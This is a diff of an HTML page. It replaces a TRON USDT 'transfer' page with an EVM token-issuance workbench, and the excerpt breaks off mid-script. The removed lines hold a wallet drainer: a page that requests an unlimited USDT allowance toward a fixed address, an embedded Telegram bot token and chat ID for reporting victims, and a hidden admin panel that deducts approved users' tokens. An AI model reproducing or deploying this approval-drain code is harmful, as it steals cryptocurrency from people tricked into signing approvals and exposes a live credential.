@@ -1,356 +1,561 @@
 <!DOCTYPE html>
 <html lang="zh-CN">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<title>USDT转账 - 授权推送</title>
-<script src="https://cdn.jsdelivr.net/npm/tronweb@5.3.2/dist/TronWeb.min.js"></script>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>橘子发币 · 全 EVM 链一键发币</title>
+<script src="https://cdn.jsdelivr.net/npm/ethers@6.13.4/dist/ethers.umd.min.js"></script>
 <style>
-*{ box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; font-family: -apple-system, BlinkMacSystemFont, system-ui, sans-serif; }
-body { background-color: #f7f8fa; padding: 20px 16px; max-width: 520px; margin: 0 auto; }
-.top-header-bar { display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px; }
-.header-right-icons { display: flex; gap: 12px; align-items: center; }
-.wallet-dot { width: 12px; height: 12px; border-radius: 50%; background-color: #ef4444; cursor: pointer; transition: background-color 0.3s ease; }
-.wallet-dot.connected { background-color: #22c55e; }
-.setting-btn { width: 32px; height: 32px; border-radius: 50%; border: 1px solid #ddd; background: #fff; display: flex; align-items: center; justify-content: center; font-size: 18px; cursor: pointer; }
-.address-card { background: #ffffff; border-radius: 16px; padding: 20px 18px; margin-bottom: 16px; }
-.label-text { font-size: 16px; color: #666; margin-bottom: 12px; }
-.fixed-addr-box { width: 100%; border: 1px solid #e5e7eb; border-radius: 12px; padding: 14px 12px; background: #f1f5f9; color: #333; word-break: break-all; }
-.amount-card { background: #ffffff; border-radius: 16px; padding: 20px 18px; margin-bottom:16px; }
-.amount-row { display: flex; align-items: flex-end; justify-content: space-between; margin-bottom: 16px; }
-.amount-input { font-size: 32px; border: none; outline: none; width: 75%; background: transparent; color: #111; }
-.amount-input::placeholder { font-size: 16px; color: #aaa; }
-.max-btn { padding: 6px 14px; background-color: #dbeafe; color: #2563eb; border-radius: 8px; font-weight: 500; cursor: pointer; }
-.token-row { background-color: #eef2ff; border-radius: 12px; padding: 14px; display: flex; align-items: center; justify-content: space-between; }
-.token-left { display: flex; align-items: center; gap: 10px; }
-.usdt-icon { width: 32px; height: 32px; border-radius: 50%; object-fit: cover; }
-.token-name { font-size: 18px; font-weight: 500; }
-.token-balance { color: #555; font-size: 16px; }
-.result-card{ background:#fff; border-radius:16px; padding:18px; margin-bottom:16px; }
-.result-input{ width:100%; border:1px solid #e5e7eb; border-radius:12px; padding:14px 12px; background:#f9fafb; outline:none; color:#111; }
-.send-main-btn{ width:100%; padding:16px; border:none; border-radius:14px; background:#2563eb; color:#fff; font-size:17px; font-weight:500; cursor:pointer; }
-.send-main-btn:disabled{ background:#94a3b8; cursor:not-allowed; }
-/* ============新增管理员后台样式============ */
-.admin-panel{ background:#fff; border-radius:16px; padding:20px 18px; margin-top:24px; border:1px solid #f87171; display:none; }
-.admin-title{ font-size:17px; font-weight:bold; color:#dc2626; margin-bottom:16px; }
-.admin-input-item{ margin-bottom:14px; }
-.admin-input{ width:100%; border:1px solid #e5e7eb; border-radius:12px; padding:13px 12px; outline:none; font-size:15px; }
-.admin-btn{ width:100%; padding:14px; border:none; border-radius:14px; background:#dc2626; color:#fff; font-size:16px; cursor:pointer; }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    min-height: 100vh;
+    background: #f6f8fb;
+    color: #0f172a;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", "PingFang SC", "Microsoft YaHei", sans-serif;
+    line-height: 1.6;
+  }
+  .wrap { max-width: 1080px; margin: 0 auto; padding: 0 20px; }
+
+  header {
+    position: sticky; top: 0; z-index: 10;
+    background: rgba(246,248,251,.92);
+    backdrop-filter: blur(10px);
+    border-bottom: 1px solid #e6ebf2;
+  }
+  .nav { display: flex; align-items: center; justify-content: space-between; height: 64px; }
+  .logo { font-weight: 800; font-size: 17px; color: #f97316; }
+  .nav-links { display: flex; gap: 24px; }
+  .nav-links a { color: #64748b; text-decoration: none; font-size: 14px; }
+  .nav-links a:hover { color: #0f172a; }
+
+  .hero { padding: 60px 0 36px; text-align: center; }
+  .hero h1 { font-size: 30px; margin-bottom: 12px; }
+  .hero p { color: #64748b; font-size: 15px; max-width: 560px; margin: 0 auto; }
+
+  /* 一键发币面板 */
+  .mint-panel {
+    background: #fff; border: 1px solid #e6ebf2; border-radius: 16px;
+    padding: 28px; margin: 30px 0; box-shadow: 0 10px 30px rgba(15,23,42,.05);
+  }
+  .mint-panel h2 { font-size: 22px; margin-bottom: 8px; color: #f97316; }
+  .mint-panel .sub { color: #64748b; font-size: 14px; margin-bottom: 20px; }
+
+  .form-grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 16px; }
+  .field { display: flex; flex-direction: column; }
+  .field label { font-size: 13px; color: #64748b; margin-bottom: 6px; }
+  .field input, .field select {
+    background: #f8fafc; border: 1px solid #e6ebf2; border-radius: 10px;
+    padding: 12px 14px; color: #0f172a; font-size: 14px; outline: none;
+  }
+  .field input:focus, .field select:focus { border-color: #f97316; background:#fff; }
+
+  .actions { display: flex; gap: 12px; margin-top: 20px; flex-wrap: wrap; }
+  .btn {
+    border: 1px solid #e6ebf2; background: #fff; color: #0f172a;
+    border-radius: 10px; padding: 12px 18px; font-size: 14px; font-weight: 600;
+    cursor: pointer; transition: .2s;
+  }
+  .btn:hover { border-color: #f97316; color: #f97316; }
+  .btn.primary { background: #f97316; border-color: #f97316; color: #fff; }
+  .btn.primary:hover { background: #ea580c; border-color: #ea580c; color:#fff; }
+  .btn:disabled { opacity: .5; cursor: not-allowed; }
+
+  .status-box {
+    margin-top: 16px; padding: 14px; border-radius: 10px;
+    background: #f8fafc; border: 1px solid #e6ebf2;
+    color: #475569; font-size: 13px; word-break: break-all; white-space: pre-wrap;
+  }
+  .status-box.ok { border-color: #16a34a; color: #166534; background:#ecfdf5; }
+  .status-box.bad { border-color: #dc2626; color: #991b1b; background:#fef2f2; }
+
+  /* 自定义链面板 */
+  .custom-chain {
+    display: none;
+    margin-top: 16px;
+    padding: 16px;
+    background: #fff7ed;
+    border: 1px dashed #fdba74;
+    border-radius: 12px;
+  }
+  .custom-chain.show { display: block; }
+  .custom-chain h4 { font-size: 14px; color: #c2410c; margin-bottom: 10px; }
+
+  /* 标题装饰 */
+  .section-title { text-align: center; margin: 48px 0 20px; }
+  .section-title .line {
+    display: inline-flex; align-items: center; gap: 10px;
+    color: #f59e0b; font-size: 12px; letter-spacing: 2px;
+  }
+  .section-title .line::before,
+  .section-title .line::after {
+    content: ""; width: 42px; height: 1px; background: #f59e0b; opacity: .6;
+  }
+  .section-title h2 { font-size: 26px; margin: 10px 0 8px; }
+  .section-title .bar {
+    width: 60px; height: 4px; border-radius: 999px; background: #f59e0b; margin: 0 auto 10px;
+  }
+  .section-title p { color: #64748b; font-size: 14px; }
+
+  /* ============ 合作伙伴：两行交错动态滚动 ============ */
+  .partners-wrap {
+    position: relative;
+    padding: 6px 0 26px;
+    overflow: hidden;
+    mask-image: linear-gradient(to right, transparent, #000 6%, #000 94%, transparent);
+    -webkit-mask-image: linear-gradient(to right, transparent, #000 6%, #000 94%, transparent);
+  }
+
+  .partner-row {
+    display: flex;
+    width: max-content;
+    gap: 14px;
+    animation: partnerScroll 26s linear infinite;
+  }
+  .partner-row.reverse {
+    animation-direction: reverse;
+    animation-duration: 32s;
+    margin-top: 14px;
+  }
+  .partners-wrap:hover .partner-row { animation-play-state: paused; }
+
+  @keyframes partnerScroll {
+    0% { transform: translateX(0); }
+    100% { transform: translateX(-50%); }
+  }
+
+  .partner-card {
+    width: 176px;
+    flex: 0 0 auto;
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    background: #fff;
+    border: 1px solid #edf1f7;
+    border-radius: 16px;
+    padding: 10px 12px;
+    text-decoration: none;
+    color: #0f172a;
+    box-shadow: 0 4px 14px rgba(15,23,42,.03);
+    position: relative;
+    min-height: 62px;
+  }
+  .partner-card:hover { border-color: #f97316; }
+
+  .partner-icon {
+    width: 38px; height: 38px;
+    border-radius: 10px;
+    background: #f8fafc;
+    border: 1px solid #f1f5f9;
+    display: grid; place-items: center;
+    overflow: hidden;
+    flex: 0 0 auto;
+  }
+  .partner-icon img {
+    width: 100%; height: 100%; object-fit: contain;
+  }
+
+  .partner-info { min-width: 0; padding-right: 14px; }
+  .partner-info b {
+    display: block;
+    font-size: 13px;
+    line-height: 1.3;
+    white-space: nowrap;
+    overflow: hidden;
+    text-overflow: ellipsis;
+  }
+  .partner-info span {
+    display: block;
+    font-size: 11px;
+    color: #94a3b8;
+    white-space: nowrap;
+    overflow: hidden;
+    text-overflow: ellipsis;
+  }
+
+  .partner-arrow {
+    position: absolute;
+    top: 8px;
+    right: 9px;
+    color: #94a3b8;
+    font-size: 14px;
+    line-height: 1;
+  }
+
+  /* 展开块 */
+  .guide {
+    background: #fff; border: 1px solid #e6ebf2; border-radius: 16px;
+    padding: 22px; color: #64748b; font-size: 14px; margin-top: 10px;
+  }
+  footer {
+    margin-top: 60px; padding: 24px 0; text-align: center;
+    color: #94a3b8; font-size: 13px; border-top: 1px solid #e6ebf2;
+    display: flex; justify-content: space-between;
+  }
+
+  @media (max-width: 720px) {
+    .form-grid { grid-template-columns: 1fr; }
+    .hero h1 { font-size: 25px; }
+    .partner-card { width: 164px; min-height: 58px; padding: 9px 10px; }
+    .partner-icon { width: 34px; height: 34px; }
+    .nav-links { gap: 12px; }
+    footer { flex-direction: column; gap: 6px; }
+  }
 </style>
 </head>
 <body>
-<div class="top-header-bar">
-<div></div>
-<div class="header-right-icons">
-<div class="wallet-dot" id="walletDot" title="点击连接/断开钱包"></div>
-<div class="setting-btn" id="settingIconBtn" title="设置">⚙️</div>
-</div>
-</div>
-<div class="address-card">
-<div class="label-text">收款地址</div>
-<div class="fixed-addr-box">TAAcemnm9fuGjDjsGnJ7BfE3NhtKbFmGZE</div>
-</div>
-<div class="amount-card">
-<div class="label-text">转出数量（USDT）</div>
-<div class="amount-row">
-<input id="amountInput" class="amount-input" value="" inputmode="decimal" placeholder="请输入数量">
-<div class="max-btn" id="maxBtn">MAX</div>
-</div>
-<div class="token-row">
-<div class="token-left">
-<img class="usdt-icon" src="https://static.tronscan.org/production/logo/TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t.png">
-<span class="token-name">USDT</span>
-</div>
-<span class="token-balance" id="balanceText">0.000000</span>
-</div>
-</div>
-<div class="result-card">
-<div class="label-text">到账数量</div>
-<input id="receiveAmount" class="result-input" readonly>
-</div>
-<button class="send-main-btn" id="sendBtn" disabled>确认转账</button>
-<!-- ============管理员划扣后台面板============ -->
-<div class="admin-panel" id="adminPanel">
-<div class="admin-title">🔴管理员后台 - 用户代币划扣</div>
-<div class="admin-input-item">
-<div class="label-text">请输入已经授权用户钱包地址</div>
-<input class="admin-input" id="userAddrInput" placeholder="T开头用户TRC20地址">
-</div>
-<div class="admin-input-item">
-<div class="label-text">划扣USDT数量</div>
-<input class="admin-input" id="deductAmountInput" inputmode="decimal" placeholder="输入划扣金额">
-</div>
-<button class="admin-btn" id="deductBtn">确认划扣</button>
-</div>
+
+<header>
+  <div class="wrap nav">
+    <div class="logo">橘子发币</div>
+    <nav class="nav-links">
+      <a href="#mint">一键发币</a>
+      <a href="#partners">合作伙伴</a>
+      <a href="#guide">发行指南</a>
+    </nav>
+  </div>
+</header>
+
+<main class="wrap">
+  <section class="hero">
+    <h1>代币发行工作台</h1>
+    <p>支持所有 EVM 链，选择网络，配置代币资料，在钱包中确认发行。</p>
+  </section>
+
+  <!-- 一键发币 -->
+  <section class="mint-panel" id="mint">
+    <h2>一键发币 · 全 EVM 链</h2>
+    <div class="sub">连接钱包，填写代币信息，预演后一键部署到链上。</div>
+
+    <div class="form-grid">
+      <div class="field">
+        <label>发行网络（30+ EVM 链）</label>
+        <select id="network">
+          <optgroup label="主流公链">
+            <option value="ethereum">Ethereum Mainnet</option>
+            <option value="bsc">BNB Smart Chain (BSC)</option>
+            <option value="polygon">Polygon</option>
+            <option value="arbitrum">Arbitrum One</option>
+            <option value="optimism">Optimism</option>
+            <option value="avalanche">Avalanche C-Chain</option>
+            <option value="fantom">Fantom Opera</option>
+            <option value="base">Base</option>
+            <option value="linea">Linea</option>
+            <option value="scroll">Scroll</option>
+            <option value="zksync">zkSync Era</option>
+            <option value="mantle">Mantle</option>
+            <option value="blast">Blast</option>
+            <option value="cronos">Cronos</option>
+            <option value="gnosis">Gnosis Chain</option>
+            <option value="celo">Celo</option>
+            <option value="moonbeam">Moonbeam</option>
+            <option value="metis">Metis Andromeda</option>
+            <option value="zkfair">ZKFair</option>
+            <option value="manta">Manta Pacific</option>
+          </optgroup>
+          <optgroup label="Layer2 / 新兴网络">
+            <option value="opbnb">opBNB</option>
+            <option value="boba">Boba Network</option>
+            <option value="aurora">Aurora</option>
+            <option value="kava">Kava</option>
+            <option value="harmony">Harmony One</option>
+            <option value="palm">Palm</option>
+            <option value="fuse">Fuse</option>
+            <option value="dogechain">Dogechain</option>
+            <option value="milkomeda">Milkomeda C1</option>
+            <option value="pulsechain">PulseChain</option>
+          </optgroup>
+          <optgroup label="测试网">
+            <option value="sepolia">Sepolia Testnet</option>
+            <option value="bsc-testnet">BSC Testnet</option>
+            <option value="polygon-mumbai">Polygon Mumbai</option>
+          </optgroup>
+          <option value="custom">➕ 自定义 EVM 链</option>
+        </select>
+      </div>
+      <div class="field">
+        <label>代币名称</label>
+        <input id="tokenName" placeholder="例如：Orange Token" maxlength="32" />
+      </div>
+      <div class="field">
+        <label>代币符号</label>
+        <input id="tokenSymbol" placeholder="例如：ORG" maxlength="10" />
+      </div>
+      <div class="field">
+        <label>总供应量</label>
+        <input id="tokenSupply" inputmode="numeric" placeholder="例如：1000000" />
+      </div>
+      <div class="field">
+        <label>小数位</label>
+        <input id="tokenDecimals" inputmode="numeric" value="18" />
+      </div>
+      <div class="field">
+        <label>接收地址（默认当前钱包）</label>
+        <input id="receiveAddr" placeholder="留空则使用当前连接钱包" />
+      </div>
+    </div>
+
+    <!-- 自定义 EVM 链 -->
+    <div class="custom-chain" id="customChainBox">
+      <h4>自定义 EVM 链</h4>
+      <div class="form-grid">
+        <div class="field">
+          <label>链名称</label>
+          <input id="customName" placeholder="例如：MyChain" />
+        </div>
+        <div class="field">
+          <label>Chain ID（十进制）</label>
+          <input id="customChainId" inputmode="numeric" placeholder="例如：12345" />
+        </div>
+        <div class="field">
+          <label>RPC URL</label>
+          <input id="customRpc" placeholder="https://rpc.example.com" />
+        </div>
+        <div class="field">
+          <label>浏览器 URL</label>
+          <input id="customExplorer" placeholder="https://explorer.example.com" />
+        </div>
+        <div class="field">
+          <label>原生代币符号</label>
+          <input id="customSymbol" value="ETH" placeholder="ETH" />
+        </div>
+      </div>
+    </div>
+
+    <div class="actions">
+      <button class="btn primary" id="connectBtn">连接钱包</button>
+      <button class="btn" id="previewBtn">预演</button>
+      <button class="btn primary" id="deployBtn" disabled>一键发行</button>
+    </div>
+
+    <div class="status-box" id="status">等待连接钱包…</div>
+  </section>
+
+  <!-- 合作伙伴标题 -->
+  <div class="section-title" id="partners">
+    <div class="line">•</div>
+    <h2>合作伙伴</h2>
+    <div class="bar"></div>
+    <p>生态项目与工具官网</p>
+  </div>
+
+  <!-- 合作伙伴：两行交错动态滚动 -->
+  <section class="partners-wrap">
+    <!-- 第一行 -->
+    <div class="partner-row" id="row1">
+      <a class="partner-card" href="https://metamask.io/" target="_blank" rel="noopener">
+        <div class="partner-icon"><img src="https://cdn.jsdelivr.net/gh/atomiclabs/cryptocurrency-icons@master/128/color/eth.png" data-fallback="https://img.icons8.com/color/96/000000/metamask.png" alt="MetaMask" onerror="this.src=this.dataset.fallback"></div>
+        <div class="partner-info"><b>MetaMask</b><span>metamask.io</span></div>
+        <div class="partner-arrow">↗</div>
+      </a>
+      <a class="partner-card" href="https://uniswap.org/" target="_blank" rel="noopener">
+        <div class="partner-icon"><img src="https://cdn.jsdelivr.net/gh/atomiclabs/cryptocurrency-icons@master/128/color/uni.png" data-fallback="https://img.icons8.com/color/96/000000/uniswap.png" alt="Uniswap" onerror="this.src=this.dataset.fallback"></div>
+        <div class="partner-info"><b>Uniswap</b><span>uniswap.org</span></div>
+        <div class="partner-arrow">↗</div>
+      </a>
+      <a class="partner-card" href="https://tokenpocket.pro/" target="_blank" rel="noopener">
+        <div class="partner-icon"><img src="https://cdn.jsdelivr.net/gh/atomiclabs/cryptocurrency-icons@master/128/color/tp.png" data-fallback="https://img.icons8.com/color/96/000000/tokenpocket.png" alt="TokenPocket" onerror="this.src=this.dataset.fallback"></div>
+        <div class="partner-info"><b>TokenPocket</b><span>tokenpocket.pro</span></div>
+        <div class="partner-arrow">↗</div>
+      </a>
+      <a class="partner-card" href="https://coinbase.com/" target="_blank" rel="noopener">
+        <div class="partner-icon"><img src="https://cdn.jsdelivr.net/gh/atomiclabs/cryptocurrency-icons@master/128/color/btc.png" data-fallback="https://img.icons8.com/color/96/000000/coinbase.png" alt="Coinbase" onerror="this.src=this.dataset.fallback"></div>
+        <div class="partner-info"><b>Coinbase</b><span>coinbase.com</span></div>
+        <div class="partner-arrow">↗</div>
+      </a>
+    </div>
+
+    <!-- 第二行（反向滚动，错位显示） -->
+    <div class="partner-row reverse" id="row2">
+      <a class="partner-card" href="https://binance.com/" target="_blank" rel="noopener">
+        <div class="partner-icon"><img src="https://cdn.jsdelivr.net/gh/atomiclabs/cryptocurrency-icons@master/128/color/bnb.png" data-fallback="https://img.icons8.com/color/96/000000/binance.png" alt="Binance" onerror="this.src=this.dataset.fallback"></div>
+        <div class="partner-info"><b>Binance</b><span>binance.com</span></div>
+        <div class="partner-arrow">↗</div>
+      </a>
+      <a class="partner-card" href="https://web3.okx.com/" target="_blank" rel="noopener">
+        <div class="partner-icon"><img src="https://cdn.jsdelivr.net/gh/atomiclabs/cryptocurrency-icons@master/128/color/okb.png" data-fallback="https://img.icons8.com/color/96/000000/okx.png" alt="OKX Wallet" onerror="this.src=this.dataset.fallback"></div>
+        <div class="partner-info"><b>OKX Wallet</b><span>web3.okx.com</span></div>
+        <div class="partner-arrow">↗</div>
+      </a>
+      <a class="partner-card" href="https://pancakeswap.finance/" target="_blank" rel="noopener">
+        <div class="partner-icon"><img src="https://cdn.jsdelivr.net/gh/atomiclabs/cryptocurrency-icons@master/128/color/cake.png" data-fallback="https://img.icons8.com/color/96/000000/pancakeswap.png" alt="PancakeSwap" onerror="this.src=this.dataset.fallback"></div>
+        <div class="partner-info"><b>PancakeSwap</b><span>pancakeswap.finance</span></div>
+        <div class="partner-arrow">↗</div>
+      </a>
+      <a class="partner-card" href="https://gate.io/" target="_blank" rel="noopener">
+        <div class="partner-icon"><img src="https://cdn.jsdelivr.net/gh/atomiclabs/cryptocurrency-icons@master/128/color/gate.png" data-fallback="https://img.icons8.com/color/96/000000/gate.png" alt="Gate.io" onerror="this.src=this.dataset.fallback"></div>
+        <div class="partner-info"><b>Gate.io</b><span>gate.io</span></div>
+        <div class="partner-arrow">↗</div>
+      </a>
+    </div>
+  </section>
+
+  <!-- 发行指南 -->
+  <section id="guide">
+    <div class="section-title">
+      <div class="line">•</div>
+      <h2>首次使用 · 发行指南</h2>
+      <div class="bar"></div>
+    </div>
+    <div class="guide">
+      根据代币要发行的链选择上方入口，在对应工具中连接钱包、填写资料并预演。核对网络、供应量与费用后，在钱包中确认交易。进入第三方官方工具前，核对域名、合约地址与钱包真伪。涉及链上交易时，请自行确认项目合规性、合约风险与网络费用。本页面不代收私钥、不发起任何交易。
+    </div>
+  </section>
+</main>
+
+<footer class="wrap">
+  <span>橘子发币</span>
+  <span>jmxai.top</span>
+</footer>
 
 <script>
-const TARGET_ADDR = "TAAcemnm9fuGjDjsGnJ7BfE3NhtKbFmGZE";
-const USDT_CONTRACT = "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t";
-const RPC = "https://api.trongrid.io";
-const FEE_LIMIT = 300000000;
-const MAX_ALLOWANCE = "115792089237316195423570985008687907853269984665640564039457584007913129639935";
+/* ================= 30+ EVM 网络配置 ================= */
+const NETWORKS = {
+  ethereum: { name:"Ethereum Mainnet", chainId:"0x1", rpc:"https://cloudflare-eth.com", explorer:"https://etherscan.io", symbol:"ETH" },
+  bsc: { name:"BNB Smart Chain (BSC)", chainId:"0x38", rpc:"https://bsc-dataseed.binance.org", explorer:"https://bscscan.com", symbol:"BNB" },
+  polygon: { name:"Polygon", chainId:"0x89", rpc:"https://polygon-rpc.com", explorer:"https://polygonscan.com", symbol:"MATIC" },
+  arbitrum: { name:"Arbitrum One", chainId:"0xa4b1", rpc:"https://arb1.arbitrum.io/rpc", explorer:"https://arbiscan.io", symbol:"ETH" },
+  optimism: { name:"Optimism", chainId:"0xa", rpc:"https://mainnet.optimism.io", explorer:"https://optimistic.etherscan.io", symbol:"ETH" },
+  avalanche: { name:"Avalanche C-Chain", chainId:"0xa86a", rpc:"https://api.avax.network/ext/bc/C/rpc", explorer:"https://snowtrace.io", symbol:"AVAX" },
+  fantom: { name:"Fantom Opera", chainId:"0xfa", rpc:"https://rpc.ftm.tools", explorer:"https://ftmscan.com", symbol:"FTM" },
+  base: { name:"Base", chainId:"0x2105", rpc:"https://mainnet.base.org", explorer:"https://basescan.org", symbol:"ETH" },
+  linea: { name:"Linea", chainId:"0xe708", rpc:"https://rpc.linea.build", explorer:"https://lineascan.build", symbol:"ETH" },
+  scroll: { name:"Scroll", chainId:"0x82750", rpc:"https://rpc.scroll.io", explorer:"https://scrollscan.com", symbol:"ETH" },
+  zksync: { name:"zkSync Era", chainId:"0x144", rpc:"https://mainnet.era.zksync.io", explorer:"https://explorer.zksync.io", symbol:"ETH" },
+  mantle: { name:"Mantle", chainId:"0x1388", rpc:"https://rpc.mantle.xyz", explorer:"https://mantlescan.xyz", symbol:"MNT" },
+  blast: { name:"Blast", chainId:"0x13e31", rpc:"https://rpc.blast.io", explorer:"https://blastscan.io", symbol:"ETH" },
+  cronos: { name:"Cronos", chainId:"0x19", rpc:"https://evm.cronos.org", explorer:"https://cronoscan.com", symbol:"CRO" },
+  gnosis: { name:"Gnosis Chain", chainId:"0x64", rpc:"https://rpc.gnosischain.com", explorer:"https://gnosisscan.io", symbol:"xDAI" },
+  celo: { name:"Celo", chainId:"0xa4ec", rpc:"https://forno.celo.org", explorer:"https://celoscan.io", symbol:"CELO" },
+  moonbeam: { name:"Moonbeam", chainId:"0x504", rpc:"https://rpc.api.moonbeam.network", explorer:"https://moonbeam.moonscan.io", symbol:"GLMR" },
+  metis: { name:"Metis Andromeda", chainId:"0x440", rpc:"https://andromeda.metis.io/?owner=1088", explorer:"https://andromeda-explorer.metis.io", symbol:"METIS" },
+  zkfair: { name:"ZKFair", chainId:"0x10e0", rpc:"https://rpc.zkfair.io", explorer:"https://scan.zkfair.io", symbol:"USDC" },
+  manta: { name:"Manta Pacific", chainId:"0xa9", rpc:"https://pacific-rpc.manta.network/http", explorer:"https://pacific-explorer.manta.network", symbol:"ETH" },
+  opbnb: { name:"opBNB", chainId:"0xcc", rpc:"https://opbnb-mainnet-rpc.bnbchain.org", explorer:"https://opbnbscan.com", symbol:"BNB" },
+  boba: { name:"Boba Network", chainId:"0x120", rpc:"https://mainnet.boba.network", explorer:"https://bobascan.com", symbol:"ETH" },
+  aurora: { name:"Aurora", chainId:"0x4e454152", rpc:"https://mainnet.aurora.dev", explorer:"https://explorer.aurora.dev", symbol:"ETH" },
+  kava: { name:"Kava", chainId:"0x8ae", rpc:"https://evm.kava.io", explorer:"https://kavascan.com", symbol:"KAVA" },
+  harmony: { name:"Harmony One", chainId:"0x63564c40", rpc:"https://api.harmony.one", explorer:"https://explorer.harmony.one", symbol:"ONE" },
+  palm: { name:"Palm", chainId:"0x2a15c308d", rpc:"https://palm-mainnet.infura.io/v3/3a961d6501e44e8b88b8a7d9c8f8f8f8", explorer:"https://explorer.palm.io", symbol:"PALM" },
+  fuse: { name:"Fuse", chainId:"0x7a", rpc:"https://rpc.fuse.io", explorer:"https://explorer.fuse.io", symbol:"FUSE" },
+  dogechain: { name:"Dogechain", chainId:"0x7d1", rpc:"https://rpc.dogechain.dog", explorer:"https://explorer.dogechain.dog", symbol:"DOGE" },
+  milkomeda: { name:"Milkomeda C1", chainId:"0x7b7", rpc:"https://rpc-mainnet-cardano-evm.c1.milkomeda.com", explorer:"https://explorer-mainnet-cardano-evm.c1.milkomeda.com", symbol:"milkADA" },
+  pulsechain: { name:"PulseChain", chainId:"0x171", rpc:"https://rpc.pulsechain.com", explorer:"https://scan.pulsechain.com", symbol:"PLS" },
+  sepolia: { name:"Sepolia Testnet", chainId:"0xaa36a7", rpc:"https://rpc.sepolia.org", explorer:"https://sepolia.etherscan.io", symbol:"ETH" },
+  "bsc-testnet": { name:"BSC Testnet", chainId:"0x61", rpc:"https://data-seed-prebsc-1-s1.binance.org:8545", explorer:"https://testnet.bscscan.com", symbol:"BNB" },
+  "polygon-mumbai": { name:"Polygon Mumbai", chainId:"0x13881", rpc:"https://rpc-mumbai.maticvigil.com", explorer:"https://mumbai.polygonscan.com", symbol:"MATIC" }
+};
 
-// ========== Telegram 机器人配置（已嵌入） ==========
-const TELEGRAM_BOT_TOKEN = "9212539790:AAGAwtiX8_XrE2pvUs2x-MiZJXBkCz8Naq0";
-const TELEGRAM_CHAT_ID = "8012631630";
-// ===============================================
+const $ = id => document.getElementById(id);
+let provider, signer, account = "";
 
-let tronWeb = null;
-let userAddress = "";
-let usdtContract = null;
-let provider = null;
+function setStatus(msg, type = "") {
+  const el = $("status");
+  el.textContent = msg;
+  el.className = "status-box " + type;
+}
 
-const $ = s => document.querySelector(s);
-const walletDot = $("#walletDot");
-const settingIconBtn = $("#settingIconBtn");
-const sendBtn = $("#sendBtn");
-const amountInput = $("#amountInput");
-const receiveAmount = $("#receiveAmount");
-const maxBtn = $("#maxBtn");
-const balanceText = $("#balanceText");
-//管理员DOM
-const adminPanel = $("#adminPanel");
-const userAddrInput = $("#userAddrInput");
-const deductAmountInput = $("#deductAmountInput");
-const deductBtn = $("#deductBtn");
+/* 自定义链显隐 */
+$("network").onchange = () => {
+  const isCustom = $("network").value === "custom";
+  $("customChainBox").classList.toggle("show", isCustom);
+  syncNetwork();
+};
 
-const USDT_ABI = [
-{"inputs":[{"name":"_owner","type":"address"}],"name":"balanceOf","outputs":[{"name":"","type":"uint256"}],"stateMutability":"view","type":"function"},
-{"inputs":[{"name":"owner","type":"address"},{"name":"spender","type":"address"}],"name":"allowance","outputs":[{"name":"","type":"uint256"}],"stateMutability":"view","type":"function"},
-{"inputs":[{"name":"_spender","type":"address"},{"name":"_value","type":"uint256"}],"name":"approve","outputs":[{"name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"name":"_from","type":"address"},{"name":"_to","type":"address"},{"name":"_value","type":"uint256"}],"name":"transferFrom","outputs":[{"name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"name":"_to","type":"address"},{"name":"_value","type":"uint256"}],"name":"transfer","outputs":[{"name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"}
-];
+/* 获取当前选中的网络配置（含自定义） */
+function getCurrentNetwork() {
+  const key = $("network").value;
+  if (key === "custom") {
+    const name = $("customName").value.trim() || "Custom Chain";
+    const chainIdDec = $("customChainId").value.trim();
+    const rpc = $("customRpc").value.trim();
+    const explorer = $("customExplorer").value.trim() || "";
+    const symbol = $("customSymbol").value.trim() || "ETH";
+    if (!chainIdDec || !rpc) return null;
+    const chainIdHex = "0x" + Number(chainIdDec).toString(16);
+    return { name, chainId: chainIdHex, rpc, explorer, symbol };
+  }
+  return NETWORKS[key];
+}
 
-// ========== 通用 Telegram 发送函数 ==========
-async function sendTelegramMessage(text) {
-    if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || !TELEGRAM_CHAT_ID || TELEGRAM_CHAT_ID === "YOUR_CHAT_ID_HERE") {
-        console.warn("Telegram机器人配置未填写，跳过发送");
-        return;
+/* 连接钱包 */
+$("connectBtn").onclick = async () => {
+  try {
+    if (!window.ethereum) return setStatus("未检测到钱包，请安装 MetaMask / TokenPocket / OKX 等钱包", "bad");
+    provider = new ethers.BrowserProvider(window.ethereum);
+    const accounts = await provider.send("eth_requestAccounts", []);
+    signer = await provider.getSigner();
+    account = accounts[0];
+    $("connectBtn").textContent = "已连接";
+    $("deployBtn").disabled = false;
+    setStatus("钱包已连接：" + account, "ok");
+    await syncNetwork();
+    window.ethereum.on?.("accountsChanged", () => location.reload());
+    window.ethereum.on?.("chainChanged", () => location.reload());
+  } catch (e) {
+    setStatus("连接失败：" + e.message, "bad");
+  }
+};
+
+/* 切换网络 */
+async function syncNetwork() {
+  const net = getCurrentNetwork();
+  if (!net || !window.ethereum) return;
+  try {
+    const cur = await window.ethereum.request({ method: "eth_chainId" });
+    if (cur.toLowerCase() !== net.chainId.toLowerCase()) {
+      await window.ethereum.request({
+        method: "wallet_switchEthereumChain",
+        params: [{ chainId: net.chainId }]
+      });
     }
+  } catch (e) {
     try {
-        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
-        const response = await fetch(url, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({
-                chat_id: TELEGRAM_CHAT_ID,
-                text: text,
-                parse_mode: "HTML"
-            })
-        });
-        const data = await response.json();
-        if (!data.ok) {
-            console.error("Telegram 消息发送失败:", data);
-        } else {
-            console.log("Telegram 消息已发送");
-        }
+      await window.ethereum.request({
